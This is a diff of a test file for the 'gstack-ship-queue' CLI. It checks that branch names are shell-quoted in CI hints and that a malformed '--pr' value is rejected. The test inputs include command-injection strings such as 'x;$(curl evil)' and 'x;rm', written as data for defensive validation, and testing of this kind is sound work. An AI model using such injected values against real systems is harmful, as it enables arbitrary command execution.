@@ -759,6 +759,8 @@ describe('ready on a PR that conflicts with the base (CHANGELOG-only conflicts, 
     for (const [name, ref] of [['x;$(curl evil)', `--ref 'x;$(curl evil)'`], ['--field', `--ref '--field'`]] as const) {
       const odd = readyWith('CONFLICTING', { check_runs: [] }, { headRefName: name });
       expect(line(odd.r.out, 'ci-hint: ')).toContain(`gh workflow run free-tests.yml ${ref} && gh workflow run windows-smoke.yml ${ref}`);
+    const badPr = spawnSync(BIN('gstack-ship-queue'), ['ready', '--pr', 'x;rm'], { encoding: 'utf8', timeout: 120_000 });
+    expect([badPr.status, badPr.stderr]).toEqual([EXIT.usage, expect.stringContaining('--pr needs a PR number')]);
     }
     const fork = readyWith('CONFLICTING', { check_runs: [] }, { isCrossRepository: true });
     expect(line(fork.r.out, 'ci-hint: ')).toBe(`ci-hint: PR conflicts with the base (no merge ref, so pull_request CI did not run on ${fork.at}) and its head is on a fork, so the free workflows cannot be dispatched here; the coordinator decides (advisory)`);
